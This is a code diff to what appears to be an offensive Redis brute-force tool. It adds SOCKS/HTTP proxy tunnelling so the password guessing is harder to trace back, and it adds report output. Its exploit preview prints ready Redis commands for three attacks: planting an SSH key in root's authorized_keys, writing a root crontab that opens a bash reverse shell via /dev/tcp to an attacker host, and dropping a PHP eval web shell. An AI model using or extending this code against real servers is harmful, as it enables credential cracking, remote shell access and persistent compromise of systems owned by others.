@@ -77,6 +77,12 @@ from tools.redis_utils import (
 from tools.brute_runner import run_brute  # R1 通用主循环
 from tools.result_writer import mask_credential, save_result
 from tools.waf_detect import WafMode, probe_waf, prompt_user_waf_mode  # WAF Round
+from tools.proxy_chain import (  # v2.2.0 P1-3: 协议级代理 (SOCKS5)
+    _ensure_socks_available,
+    parse_proxy_args,
+    patch_socket_create_connection,
+)
+from setting.color import env_disables_color, cprint  # codereview M1+M3: 走 baseline 统一接口 + GBK-safe print
 
 # L3:日志配置走顶层入口(dispatch + 直接运行都幂等)
 from darkhunter.logging_setup import configure_root_logger
@@ -232,17 +238,20 @@ def _resolve_waf_mode(args, host, port, timeout):
 
 def scan_single(host, port, passwords, threads=10, timeout=3, delay=0,
                 max_errors=MAX_ERRORS_DEFAULT, server_type="auto", no_split=False,
-                use_split=True, username=None, requirepass_only=False):
+                use_split=True, username=None, requirepass_only=False,
+                proxy_type=None, proxy_host=None, proxy_port=None,
+                proxy_skip_precheck=False,
+                proxy_user=None, proxy_pass=None):
     """单主机爆破(走 TCP 全随机分片),返回 [(host, port, password), ...](R1:走 run_brute)
 
     Round 3: 加 server_type + no_split 参数, 透传到 try_redis_login → RedisRawClient。
     WAF Round: 加 use_split 主开关; no_split 保留作 alias。优先级 use_split > no_split。
     Round 4: 加 username (Redis 6+ ACL) + requirepass_only (强制不走 ACL)。
-    """
-    if not precheck_port(host, port, timeout=timeout):
-        logger.error(f"[-] {host}:{port} 端口不可达")
-        return []
 
+    v2.2.0 P1-3: proxy_type/host/port — 全部 socket.create_connection 走 SOCKS 代理
+    (用 patch_socket_create_connection contextmanager 包住整个 run_brute)。
+    v2.3.1 codereview Proxy-#1: precheck_port 移进 with 块。
+    """
     use_split_final = use_split and not no_split
     if requirepass_only:
         # Round 4: 强制 server_type=5 (跳过 HELLO 2),不走 ACL
@@ -259,13 +268,25 @@ def scan_single(host, port, passwords, threads=10, timeout=3, delay=0,
                                no_split=not use_split_final)
 
     tasks = [(host, port, pwd, timeout, delay) for pwd in ordered]
-    ret = run_brute(
-        try_login=_try_login,
-        tasks=tasks,
-        threads=threads, max_errors=max_errors,
-        host_port_label=f"{host}:{port} (TCP 全随机分片已启用)" if use_split_final
-                        else f"{host}:{port} (--waf-mode off 禁用分片)",
-    )
+    # P1-3: 整个 run_brute 阶段 (含 precheck + worker 连接) 都走 SOCKS 代理
+    # Proxy-#1: precheck 也移进 with 块 (代理启用时端口预探测也走 socks)
+    with patch_socket_create_connection(proxy_type, proxy_host, proxy_port,
+                                  proxy_user=proxy_user, proxy_pass=proxy_pass):
+        if proxy_skip_precheck:
+            logger.info(f"[*] --proxy-skip-precheck 跳过 {host}:{port} 端口预探测")
+            precheck_ok = True
+        else:
+            precheck_ok = precheck_port(host, port, timeout=timeout)
+        if not precheck_ok:
+            logger.error(f"[-] {host}:{port} 端口不可达")
+            return []
+        ret = run_brute(
+            try_login=_try_login,
+            tasks=tasks,
+            threads=threads, max_errors=max_errors,
+            host_port_label=f"{host}:{port} (TCP 全随机分片已启用)" if use_split_final
+                            else f"{host}:{port} (--waf-mode off 禁用分片)",
+        )
     return [(t[0], t[1], t[2]) for t in ret["found"]]
 
 
@@ -397,6 +418,29 @@ def build_parser():
     parser.add_argument("--requirepass-only", action="store_true",
                         help="强制不走 ACL(只测 requirepass 密码), 兼容 5.x 部署不探测 HELLO 2")
     parser.add_argument("--output", help="结果输出文件")
+    parser.add_argument("--report", choices=["html", "json", "md"], default=None,
+                        help="扫描后自动生成报告 (html/json/md, 默认不生成, 保持向后兼容)")
+    # === v2.2.0 P1-3 协议级代理 (SOCKS4/5/HTTP CONNECT) ===
+    # 三者同时传才生效; 只传一个或两个 → main() 校验失败 exit 2
+    parser.add_argument("--proxy-type", choices=["socks4", "socks5", "socks5h", "http"],
+                        default=None,
+                        help="代理类型 (socks5/socks4/socks5h/http, 默认 None 不走代理)")
+    parser.add_argument("--proxy-host", default=None,
+                        help="代理主机 IP")
+    parser.add_argument("--proxy-port", type=int, default=None,
+                        help="代理端口")
+    # === v2.3.1 codereview Proxy-#1: --proxy-skip-precheck ===
+    parser.add_argument("--proxy-skip-precheck", action="store_true",
+                        help="代理启用时跳过端口预探测 (with 块内 precheck_port 不再调); "
+                             "默认 False (推荐保持预探测, 防代理挂时无效爆破)")
+    # === v2.3.1 codereview Proxy-#11: --proxy-user/--proxy-pass ===
+    # PySocks 1.7.1 不支持 SOCKS5 user/pass 鉴权 (RFC 1929 未实现),
+    # 这俩 flag 当前仅占位 + warning; 完整鉴权需自实现 SOCKS5 协议握手,
+    # v2.3.2 跟进。
+    parser.add_argument("--proxy-user", default=None,
+                        help="SOCKS5 代理鉴权用户名 (v3.0 RFC 1929 自实现, socks5/socks5h 生效)")
+    parser.add_argument("--proxy-pass", default=None,
+                        help="SOCKS5 代理鉴权密码 (v3.0 RFC 1929 自实现, socks5/socks5h 生效)")
     return parser
 
 
@@ -411,9 +455,27 @@ def main():
 
     # Round 6: 日志级别 + 颜色控制 (早于 startup 校验, 让校验错误也走静音模式)
     _set_log_level(args)
-    if args.no_color or os.environ.get("NO_COLOR") is not None:
+    if args.no_color or env_disables_color():
         from setting.color import set_enabled
         set_enabled(False)
+
+    # P1-3: 协议级代理参数校验 — 三者必须同传 (或同不传)
+    # Proxy-#19: 异常时 parser.print_usage + exit 2 (argparse 风格退出码 + 用法提示)
+    try:
+        proxy_type, proxy_host, proxy_port, proxy_user, proxy_pass = parse_proxy_args(args, parser=parser)
+    except (SystemExit, ValueError) as e:
+        if isinstance(e, ValueError):
+            logger.error(f"[--proxy-*] {e}")
+            try:
+                parser.print_usage(sys.stderr)
+            except Exception:
+                pass
+            sys.exit(2)
+        raise  # SystemExit 直接放行
+
+    # Proxy-#11: --proxy-user 必须搭配 --proxy-pass; 反之亦然
+    if (args.proxy_user and not args.proxy_pass) or (args.proxy_pass and not args.proxy_user):
+        parser.error("[--proxy-*] --proxy-user 和 --proxy-pass 必须同时传")
 
     # Round 2: startup 校验
     _validate_runtime_args(args)
@@ -428,6 +490,32 @@ def main():
         logger.error("密码字典为空")
         sys.exit(2)
 
+    # P1-3: 启用代理时打一行 INFO 日志 (含 PySocks ImportError 早失败)
+    if proxy_type:
+        # Proxy-#34: 抽 _ensure_socks_available 公共助手替代 4 份重复
+        try:
+            _ensure_socks_available(proxy_type)
+            logger.info(
+                f"[--proxy-*] 启用 {proxy_type} 代理: {proxy_host}:{proxy_port}"
+                + (f" (user={args.proxy_user})" if args.proxy_user else "")
+            )
+        except ImportError as e:
+            logger.error(
+                f"[--proxy-*] PySocks 未安装, 无法使用代理: {e}. "
+                f"pip install PySocks>=1.7.1 后重试。"
+            )
+            sys.exit(1)
+        # Proxy-#11 v3.0 收尾: SOCKS5 user/pass 自实现 (RFC 1929) 已落地 (proxy_chain._socks5_connect_with_auth)
+        if args.proxy_user:
+            if proxy_type in ("socks5", "socks5h"):
+                logger.info(
+                    f"[--proxy-*] SOCKS5 user/pass 鉴权启用 (RFC 1929 自实现), proxy-chain 内握手"
+                )
+            else:
+                logger.warning(
+                    f"[--proxy-*] {proxy_type} 协议不支持 user/pass 鉴权, --proxy-user={args.proxy_user} 仍占位无效"
+                )
+
     # WAF Round: 探测后决定是否分片
     use_split = _resolve_waf_mode(args, args.host, args.port, args.timeout)
 
@@ -439,6 +527,9 @@ def main():
         no_split=(not use_split) or args.no_split_handshake,
         username=args.username,
         requirepass_only=args.requirepass_only,
+        proxy_type=proxy_type, proxy_host=proxy_host, proxy_port=proxy_port,
+        proxy_skip_precheck=args.proxy_skip_precheck,  # Proxy-#1
+        proxy_user=proxy_user, proxy_pass=proxy_pass,  # v3.0 Proxy-#11
     )
 
     if not found:
@@ -453,13 +544,45 @@ def main():
             logger.error(f"落盘失败: {e}")
             sys.exit(1)
 
+    # === --report opt-in: 落盘后生成报告 (P0-3) ===
+    if getattr(args, 'report', None):
+        try:
+            from tools.report_generator import generate_report
+            import time as _time  # Path 走文件顶部 from pathlib import Path (P1-3 v2.2.0 修 UnboundLocalError)
+            _end_time = _time.strftime('%Y-%m-%d %H:%M:%S')
+            _target = getattr(args, 'host', None) or str(args)
+            _metadata = {
+                'tool': 'redis-brute',
+                'target_range': str(_target),
+                'operator': os.environ.get('USERNAME') or os.environ.get('USER') or 'unknown',
+                'scan_start_time': getattr(args, '_start_time', _end_time),
+                'scan_end_time': _end_time,
+            }
+            # v2.3.0 codereview B-004: --report 必须 --output 非空;否则给明确指引并跳过
+            if not args.output:
+                logger.warning(
+                    "[--report] 需要先传 --output 才能生成报告 (例: --output result.txt --report html). "
+                    "已跳过报告生成。"
+                )
+                return 0
+            _output_path = Path(args.output).with_suffix(f'.{args.report}')
+            generate_report(
+                results_dir=Path(args.output).parent,
+                output_path=_output_path,
+                fmt=args.report,
+                metadata=_metadata,
+            )
+            print(f"[+] 报告已生成: {_output_path}")
+        except Exception as e:
+            logger.warning(f"[--report] 报告生成失败 (不阻断主流程): {e}")
+
     # Round 6: --dry-run-exploit 跳过交互菜单, 只预览
     if args.dry_run_exploit:
         logger.info(f"[DRY-RUN] {host}:{port} 命中弱口令 (已遮蔽), 跳过 exploit 菜单")
-        print(f"\n[*] 预览: redis-cli -h {host} -p {port} -a {mask_credential(pwd)}")
-        print(f"    1) CONFIG SET dir /root/.ssh && CONFIG SET dbfilename authorized_keys && SET hacker '<SSH 公钥>' && SAVE")
-        print(f"    2) CONFIG SET dir /var/spool/cron && CONFIG SET dbfilename root && SET hacker '* * * * * /bin/bash -i >& /dev/tcp/<LHOST>/<LPORT> 0>&1' && SAVE  # 写入 crontab 反弹")
-        print(f"    3) CONFIG SET dir /opt/lampp/htdocs/ && CONFIG SET dbfilename shell.php && SET hacker '<?php @eval($_POST[0]);?>' && SAVE")
+        cprint(f"\n[*] 预览: redis-cli -h {host} -p {port} -a {mask_credential(pwd)}")
+        cprint(f"    1) CONFIG SET dir /root/.ssh && CONFIG SET dbfilename authorized_keys && SET hacker '<SSH 公钥>' && SAVE")
+        cprint(f"    2) CONFIG SET dir /var/spool/cron && CONFIG SET dbfilename root && SET hacker '* * * * * /bin/bash -i >& /dev/tcp/<LHOST>/<LPORT> 0>&1' && SAVE  # 写入 crontab 反弹")
+        cprint(f"    3) CONFIG SET dir /opt/lampp/htdocs/ && CONFIG SET dbfilename shell.php && SET hacker '<?php @eval($_POST[0]);?>' && SAVE")
         return
 
     # Round 7: --exploit 强制进入菜单 (跳过 y/n prompt)
